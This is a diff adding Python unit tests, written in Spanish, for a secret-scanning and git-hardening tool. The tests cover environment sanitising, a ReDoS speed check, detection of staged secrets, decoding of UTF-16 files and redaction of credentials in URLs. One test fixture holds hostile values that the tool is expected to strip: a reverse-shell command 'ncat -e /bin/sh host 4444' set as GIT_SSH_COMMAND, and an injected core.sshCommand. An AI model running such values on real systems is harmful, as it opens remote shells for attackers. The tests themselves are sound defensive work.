@@ -75,13 +75,19 @@ class TestGitHardeningYEsRepoGit(unittest.TestCase):
     def test_argumentos_git_local_y_clonar_endurecidos(self) -> None:
         args_local = va._argumentos_git_local(Path("."))
         pares_local = list(zip(args_local, args_local[1:]))
-        self.assertIn(("-c", "safe.directory=*"), pares_local)
         self.assertIn(("-c", "protocol.allow=never"), pares_local)
+        self.assertIn(("-c", "log.showSignature=false"), pares_local)
+        self.assertIn(("-c", "core.pager=cat"), pares_local)
+        self.assertIn(("-c", "gpg.program=false"), pares_local)
+        # safe.directory=* queda FUERA: los errores de propiedad deben propagarse (código 3).
+        self.assertNotIn(("-c", "safe.directory=*"), pares_local)
 
         comandos: list[list[str]] = []
+        kwargs_clonar: dict = {}
 
         def fake_run(cmd, **kwargs):
             comandos.append(cmd)
+            kwargs_clonar.update(kwargs)
             return subprocess.CompletedProcess(cmd, 0, b"", b"")
 
         with mock.patch.object(va, "_verificar_git"), mock.patch.object(subprocess, "run", side_effect=fake_run):
@@ -90,6 +96,8 @@ class TestGitHardeningYEsRepoGit(unittest.TestCase):
         self.assertEqual(len(comandos), 1)
         pares_clone = list(zip(comandos[0], comandos[0][1:]))
         self.assertIn(("-c", "protocol.ext.allow=never"), pares_clone)
+        self.assertIn(("-c", "core.sshCommand=ssh -o BatchMode=yes"), pares_clone)
+        self.assertEqual(kwargs_clonar.get("timeout"), 180)
 
     def test_es_repo_git_carpeta_plana_vs_repo_real(self) -> None:
         with tempfile.TemporaryDirectory() as tmp:
@@ -150,6 +158,21 @@ class TestGitHardeningYEsRepoGit(unittest.TestCase):
             self.assertEqual(entornos_capturados[0]["LC_MESSAGES"], "C")
             self.assertEqual(entornos_capturados[0]["LANGUAGE"], "C")
             self.assertEqual(entornos_capturados[0].get("LC_CTYPE"), os.environ.get("LC_CTYPE"))
+
+    def test_entorno_git_sanitiza_variables_peligrosas(self) -> None:
+        hostiles = {
+            "GIT_DIR": "/tmp/pwned",
+            "GIT_SSH_COMMAND": "ncat -e /bin/sh host 4444",
+            "GIT_WORK_TREE": "/etc",
+            "GIT_EXTERNAL_DIFF": "/tmp/evil.sh",
+            "GIT_CONFIG_PARAMETERS": "'core.sshCommand=evil'",
+        }
+        with mock.patch.dict(os.environ, hostiles):
+            entorno = va._entorno_git(sin_red=True)
+        for clave in hostiles:
+            self.assertNotIn(clave, entorno)
+        self.assertEqual(entorno.get("GIT_CONFIG_NOSYSTEM"), "1")
+        self.assertEqual(entorno.get("GIT_TERMINAL_PROMPT"), "0")
 
 
 class TestDrenajeStderr(unittest.TestCase):
@@ -267,6 +290,21 @@ class TestDeteccionH02(unittest.TestCase):
                     any(h["categoria"] == categoria and h["regla"] == regla and h["gravedad"] == "critical" for h in res),
                     f"No se detectó {regla}: {res}",
                 )
+
+    def test_rendimiento_sin_backtracking_cuadratico(self) -> None:
+        import time
+
+        # 64 KiB de [\w.-] sin palabras clave: el antiguo lookahead de CLAVE_QUOTED
+        # recorría cada posición con backtracking O(n), volviéndose cuadrático (ReDoS).
+        contenido = ("a." * 32768).encode("utf-8")
+        inicio = time.perf_counter()
+        va.escanear_contenido(contenido, ".env")
+        duracion = time.perf_counter() - inicio
+        self.assertLess(
+            duracion,
+            1.0,
+            f"escaneo demasiado lento ({duracion:.2f}s): posible ReDoS cuadrático",
+        )
 
 
 class TestFalsosPositivosH06(unittest.TestCase):
@@ -531,6 +569,170 @@ class TestCliYRenamesH07(unittest.TestCase):
             self.assertEqual(por_archivo.get("old.txt"), c1)
             self.assertEqual(por_archivo.get("new.txt"), c2)
             self.assertNotEqual(c1, c2)
+
+
+class TestStagedH08(unittest.TestCase):
+    def test_auditoria_staged_detecta_secreto_limpiado_del_disco(self) -> None:
+        token = _crear_token_github()
+        huella_token = va.huella(token.encode("utf-8"))
+        with tempfile.TemporaryDirectory() as tmp:
+            repo = _init_repo(Path(tmp) / "repo")
+            (repo / ".gitignore").write_text(".env\n", encoding="utf-8")
+            (repo / "README.md").write_text("ok\n", encoding="utf-8")
+            _ejecutar_git(repo, "add", ".")
+            _ejecutar_git(repo, "commit", "-m", "init")
+
+            # Agregamos un secreto al índice y luego lo borramos del disco.
+            (repo / "leak.py").write_text(f'TOKEN = "{token}"\n', encoding="utf-8")
+            _ejecutar_git(repo, "add", "leak.py")
+            (repo / "leak.py").unlink()
+
+            # El modo normal ya no lo ve (no está en disco ni en HEAD).
+            inf_normal = va.auditar(str(repo), historial=False)
+            self.assertFalse(any(h.huella == huella_token for h in inf_normal.hallazgos))
+
+            # El modo staged sí lo detecta en el índice.
+            inf_staged = va.auditar(str(repo), staged=True)
+            hallazgos = [h for h in inf_staged.hallazgos if h.huella == huella_token]
+            self.assertTrue(hallazgos)
+            self.assertTrue(all(h.lugar == "staged" for h in hallazgos))
+            self.assertTrue(all(h.commit is None for h in hallazgos))
+
+    def test_staged_mensaje_y_sin_fuga_del_valor(self) -> None:
+        token = _crear_token_github()
+        with tempfile.TemporaryDirectory() as tmp:
+            repo = _init_repo(Path(tmp) / "repo")
+            (repo / ".gitignore").write_text(".env\n", encoding="utf-8")
+            (repo / "README.md").write_text("ok\n", encoding="utf-8")
+            _ejecutar_git(repo, "add", ".")
+            _ejecutar_git(repo, "commit", "-m", "init")
+            (repo / "leak.py").write_text(f'TOKEN = "{token}"\n', encoding="utf-8")
+            _ejecutar_git(repo, "add", "leak.py")
+            (repo / "leak.py").unlink()
+
+            informe = va.auditar(str(repo), staged=True)
+            buf = io.StringIO()
+            va.imprimir(informe, "low", archivo=buf)
+            self.assertIn("· en el índice (staged, sin commit)", buf.getvalue())
+            self.assertNotIn(token, buf.getvalue())
+
+    def test_staged_rechaza_bare_y_url(self) -> None:
+        with tempfile.TemporaryDirectory() as tmp:
+            repo = _init_repo(Path(tmp) / "repo")
+            (repo / "README.md").write_text("ok\n", encoding="utf-8")
+            _ejecutar_git(repo, "add", ".")
+            _ejecutar_git(repo, "commit", "-m", "init")
+            bare = _crear_repo_bare(repo, Path(tmp) / "repo.git")
+            with self.assertRaises(ValueError):
+                va.auditar(str(bare), staged=True)
+            with self.assertRaises(ValueError):
+                va.auditar("https://github.com/org/repo.git", staged=True)
+
+
+class TestOmitidosH09(unittest.TestCase):
+    def test_fallar_si_omitidos_devuelve_1(self) -> None:
+        with tempfile.TemporaryDirectory() as tmp:
+            carpeta = Path(tmp) / "repo"
+            carpeta.mkdir()
+            (carpeta / "grande.bin").write_bytes(b"x" * 100)  # > 1 byte de umbral
+
+            buf1, err1 = io.StringIO(), io.StringIO()
+            with redirect_stdout(buf1), redirect_stderr(err1):
+                codigo_sin = va.main([str(carpeta), "--max-mb", "0.000001"])
+            self.assertEqual(codigo_sin, va.SALIDA_LIMPIA)
+
+            buf2, err2 = io.StringIO(), io.StringIO()
+            with redirect_stdout(buf2), redirect_stderr(err2):
+                codigo_con = va.main([str(carpeta), "--max-mb", "0.000001", "--fallar-si-omitidos"])
+            self.assertEqual(codigo_con, va.SALIDA_HALLAZGOS)
+            self.assertIn("superan --max-mb", buf2.getvalue())
+
+
+class TestUnicodeH10(unittest.TestCase):
+    def test_utf16_detecta_secreto(self) -> None:
+        token = _crear_token_github()
+        contenido = f'DB_PASSWORD="SuperSecret123!"\nGH="{token}"\n'.encode("utf-8")
+        for enc in ("utf-16", "utf-16-le", "utf-16-be"):
+            with self.subTest(enc=enc):
+                datos = contenido.decode("utf-8").encode(enc)
+                res = va.escanear_contenido(datos, ".env")
+                self.assertTrue(
+                    any(h["categoria"] == "github_token" for h in res), f"{enc}: token no detectado"
+                )
+                self.assertTrue(
+                    any(h["categoria"] == va.GENERICA for h in res), f"{enc}: password no detectado"
+                )
+
+    def test_utf8_bom_detecta_secreto(self) -> None:
+        token = _crear_token_github()
+        datos = f'GH_TOKEN="{token}"\n'.encode("utf-8")
+        res = va.escanear_contenido(b"\xef\xbb\xbf" + datos, ".env")
+        self.assertTrue(any(h["categoria"] == "github_token" for h in res))
+
+
+class TestEscapeControlH11(unittest.TestCase):
+    def test_imprimir_escapa_caracteres_de_control(self) -> None:
+        h = va.Hallazgo(
+            gravedad="high",
+            categoria="github_token",
+            regla="github-token",
+            archivo="evil\x1b[2J\x07.txt",
+            linea=1,
+            lugar="actual",
+        )
+        informe = va.Informe(objetivo=".", generado="x", hallazgos=[h])
+        buf = io.StringIO()
+        va.imprimir(informe, "low", archivo=buf)
+        salida = buf.getvalue()
+        self.assertNotIn("\x1b", salida)
+        self.assertNotIn("\x07", salida)
+        self.assertIn("\\x1b", salida)
+        self.assertIn("\\x07", salida)
+
+
+class TestSinHuellaYErroresH12(unittest.TestCase):
+    def test_sin_huella_omite_huellas(self) -> None:
+        token = _crear_token_github()
+        with tempfile.TemporaryDirectory() as tmp:
+            repo = _init_repo(Path(tmp) / "repo")
+            (repo / "a.py").write_text(f'TOKEN="{token}"\n', encoding="utf-8")
+            inf = va.auditar(str(repo), historial=False, sin_huella=True)
+            self.assertTrue(inf.hallazgos)
+            self.assertTrue(all(h.huella is None for h in inf.hallazgos))
+            inf2 = va.auditar(str(repo), historial=False)
+            self.assertTrue(all(h.huella is not None for h in inf2.hallazgos))
+
+    def test_main_captura_oserror_devuelve_3(self) -> None:
+        with tempfile.TemporaryDirectory() as tmp:
+            with mock.patch.object(va, "auditar", side_effect=OSError("disco lleno")):
+                err = io.StringIO()
+                with redirect_stderr(err):
+                    codigo = va.main([str(Path(tmp))])
+                self.assertEqual(codigo, va.SALIDA_FALLA)
+
+
+class TestOcultarYHeadSinCommitsH13(unittest.TestCase):
+    def test_redacta_query_params_sensibles(self) -> None:
+        casos = [
+            ("https://host/repo?access_token=SECRETO123", "https://host/repo?access_token=***"),
+            ("https://host/x?token=abc&pagina=2", "https://host/x?token=***&pagina=2"),
+            ("https://host/x?X-Amz-Signature=deadbeef", "https://host/x?X-Amz-Signature=***"),
+            ("https://host/x?code=AUTH123&state=xyz", "https://host/x?code=***&state=xyz"),
+        ]
+        for entrada, esperado in casos:
+            with self.subTest(entrada=entrada):
+                self.assertEqual(va.ocultar_credenciales_url(entrada), esperado)
+        self.assertEqual(va.ocultar_credenciales_url("https://user:pw@host/repo"), "https://***@host/repo")
+
+    def test_no_redacta_url_sin_credenciales(self) -> None:
+        self.assertEqual(va.ocultar_credenciales_url("https://host/repo/path?page=2"), "https://host/repo/path?page=2")
+
+    def test_auditar_repositorio_sin_commits_no_falla(self) -> None:
+        with tempfile.TemporaryDirectory() as tmp:
+            repo = _init_repo(Path(tmp) / "repo")  # git init sin commits (HEAD no nato)
+            (repo / "a.txt").write_text("hola\n", encoding="utf-8")
+            informe = va.auditar(str(repo), historial=True)
+            self.assertGreaterEqual(informe.archivos_revisados, 1)
 
 
 if __name__ == "__main__":
